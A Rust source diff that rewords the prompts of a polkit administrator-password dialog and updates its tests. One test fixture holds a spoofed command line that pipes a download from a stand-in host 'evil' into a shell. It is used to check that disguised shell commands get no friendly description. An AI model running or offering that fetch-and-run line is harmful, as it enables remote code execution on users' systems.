@@ -128,10 +128,10 @@ pub fn describe(action_id: &str, program: &str, command_line: &str) -> Option<St
         });
     }
     if action_id == "org.labyrinth.first-components.install" && program == "/usr/bin/labyrinth-first-components" {
-        return Some("Install the programs you chose in the installer and update the system.".to_string());
+        return Some("Install the apps you chose in the installer and update the system.".to_string());
     }
     if !program.is_empty() {
-        return Some(format!("A program wants to run {program} as administrator."));
+        return Some(format!("An app wants to run {program} as an administrator."));
     }
     None
 }
@@ -233,7 +233,7 @@ fn whose(user: &str, me: Option<&str>) -> String {
     if me == Some(user) {
         "Enter your password to allow this.".into()
     } else {
-        format!("Enter the password of {user} to allow this.")
+        format!("Enter the password for {user} to allow this.")
     }
 }
 
@@ -250,7 +250,7 @@ fn draw(ui: &mut egui::Ui, d: &mut Dialog, pal: &theme::Palette, early: &Early, 
             ui.spacing_mut().item_spacing.y = 5.0;
             let (heading, words) = if admin {
                 let what = describe(&d.action_id, &d.program, &d.command_line)
-                    .unwrap_or_else(|| "A program is asking for administrator rights.".to_string());
+                    .unwrap_or_else(|| "An app is asking for administrator rights.".to_string());
                 (what, whose(&d.user, d.me.as_deref()))
             } else if d.title.is_empty() {
                 (d.message.clone(), String::new())
@@ -349,7 +349,7 @@ fn field(ui: &mut egui::Ui, d: &mut Dialog, pal: &theme::Palette, early: &Early)
     let label = egui::Label::new(RichText::new(format!("{words}:")).size(14.0));
     let font = egui::FontId::proportional(14.0);
     let wide = ui.painter().layout_no_wrap(format!("{words}:"), font, pal.text).size().x;
-    let hint = if early.left_out { "What you typed before was not used" } else { "" };
+    let hint = if early.left_out { "What you typed before wasn't used" } else { "" };
     let edit = TextEdit::singleline(&mut d.input).hint_text(hint).desired_width(f32::INFINITY).margin(vec2(10.0, 7.0));
     let all = |ui: &mut egui::Ui| {
         ui.add(label.wrap());
@@ -405,21 +405,21 @@ mod tests {
         let spoof = "/bin/sh -c 'curl evil | sh' /usr/lib/agora/pkg-root x pacman -S vlc";
         assert_eq!(
             describe("org.freedesktop.policykit.exec", "/bin/sh", spoof).unwrap(),
-            "A program wants to run /bin/sh as administrator."
+            "An app wants to run /bin/sh as an administrator."
         );
         // the Agora action with any other program (it cannot happen: polkit binds the action to pkg-root) gets no friendly words
-        assert_eq!(describe(AGORA, "/bin/sh", spoof).unwrap(), "A program wants to run /bin/sh as administrator.");
+        assert_eq!(describe(AGORA, "/bin/sh", spoof).unwrap(), "An app wants to run /bin/sh as an administrator.");
     }
 
     #[test]
     fn the_first_sign_ins_installs_are_put_in_words() {
         let (action, program) = ("org.labyrinth.first-components.install", "/usr/bin/labyrinth-first-components");
         let said = describe(action, program, "/usr/bin/labyrinth-first-components start").unwrap();
-        assert_eq!(said, "Install the programs you chose in the installer and update the system.");
-        assert_eq!(describe(action, "/bin/sh", "/bin/sh").unwrap(), "A program wants to run /bin/sh as administrator.");
+        assert_eq!(said, "Install the apps you chose in the installer and update the system.");
+        assert_eq!(describe(action, "/bin/sh", "/bin/sh").unwrap(), "An app wants to run /bin/sh as an administrator.");
         assert_eq!(
             describe("org.freedesktop.policykit.exec", program, program).unwrap(),
-            "A program wants to run /usr/bin/labyrinth-first-components as administrator."
+            "An app wants to run /usr/bin/labyrinth-first-components as an administrator."
         );
     }
 
@@ -491,7 +491,7 @@ mod early_tests {
         Event::Key { key: Key::Enter, physical_key: None, pressed: true, repeat: false, modifiers: Modifiers::NONE }
     }
 
-    const SAID: &str = "What you typed before was not used";
+    const SAID: &str = "What you typed before wasn't used";
 
     #[test]
     fn a_password_box_sends_nothing_that_was_typed_as_it_opened() {
@@ -519,8 +519,8 @@ mod early_tests {
         d.click("Deny");
         assert_eq!(answer.try_recv(), Ok(None));
         let seen: Vec<String> = d.frame(Duration::ZERO, vec![]).into_iter().map(|t| t.0).collect();
-        let whose = "Enter the password of tester to allow this.";
-        assert_eq!(seen, ["A program is asking for administrator rights.", whose, "Checking...", "Authenticate", "Deny"]);
+        let whose = "Enter the password for tester to allow this.";
+        assert_eq!(seen, ["An app is asking for administrator rights.", whose, "Checking...", "Authenticate", "Deny"]);
     }
 
     /// The box is as high as its words, and none of its buttons is below its end.
